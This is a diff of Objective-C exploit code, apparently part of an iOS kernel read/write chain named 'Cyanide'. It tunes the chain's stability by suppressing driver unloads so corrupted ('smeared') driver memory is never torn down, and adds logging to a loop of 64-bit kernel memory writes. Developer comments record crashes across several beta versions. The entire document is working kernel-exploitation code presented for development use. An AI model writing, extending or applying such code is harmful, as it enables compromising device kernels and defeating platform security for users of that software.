@@ -335,6 +335,22 @@ static BOOL KRWSessionWrite(KRWContext *context, uint64_t address,
     [self emit:[NSString stringWithFormat:@"KRW REPLY HOOK %@",
         [_transport replyHookStatus]]];
 
+    // beta55: suppressUnloads from the VERY TOP of begin. The bomb is the
+    // driver's teardown of a program whose driver-side resource field the
+    // carrier's redirect engine smeared; teardown runs on the next UNLOAD.
+    // Beta52/53/54 all died exactly REPAIR-start +9 s (42 writes x ~0.2 s:
+    // the write-back completes, then the delayed 1.5 s unload tickets for
+    // the S2+REPAIR loads all drain and the teardown walk detonates) -- and
+    // no crash report, no panic-full: the app itself dies. Beta51's
+    // suppress-on-first-repair flipped it only after dozens of unloads had
+    // already run (died 3 s later in inspect). Zero tickets for the whole
+    // session strictly dominates: leak the programs (carrier prep already
+    // holds 159; the hold is 4.6 GB), never unload, never tear down, never
+    // detonate. The per-load tickets still decrement the pending counter
+    // (performUnloadTicket's suppress path leaks the objects and keeps the
+    // counter honest).
+    _transport.suppressUnloads = YES;
+
     // A previous Cyanide process killed mid-session can leave the two
     // host_statistics64 output pointers aimed at its last read target. The
     // next prime would write statistics into that stale address (observed as
@@ -631,8 +647,10 @@ static BOOL KRWSessionWrite(KRWContext *context, uint64_t address,
     // carrier load (panic #7: socket-inspect +39 s).
     [self startKeepAlivePing];
     // Unload trace + suppression reset: every unload decision lands in the
-    // chain log; the first repair flips suppressUnloads on (panic #11).
-    _transport.suppressUnloads = NO;
+    // chain log; suppressUnloads is flipped YES at the TOP of begin in
+    // beta55 (see there) -- reset here is removed, the later first-repair
+    // flip stays as a no-op.
+    // (beta55: was `_transport.suppressUnloads = NO;`)
     [self emit:[NSString stringWithFormat:@"KRW ANE API %@",
         [_transport aneClientApiDump]]];
     [self emit:@"KRW ANE IVARS start"];
@@ -1254,6 +1272,11 @@ static BOOL KRWSessionWrite(KRWContext *context, uint64_t address,
         NSError *error = nil;
         if ([self write64ExactAtAddress:address value:value error:&error]) {
             ++wrote;
+            // beta55: per-write line -- beta52/53/54 died REPAIR+9 s with
+            // no summary line; the per-write log names the exact write the
+            // session dies at (if it is a write and not the phase end).
+            [self emit:[NSString stringWithFormat:@"KRW SMEAR REPAIR "
+                              @"+0x%03x ok", baseline->offset]];
         } else {
             [self emit:[NSString stringWithFormat:
                 @"KRW SMEAR REPAIR +0x%03zx failed %@", baseline->offset,
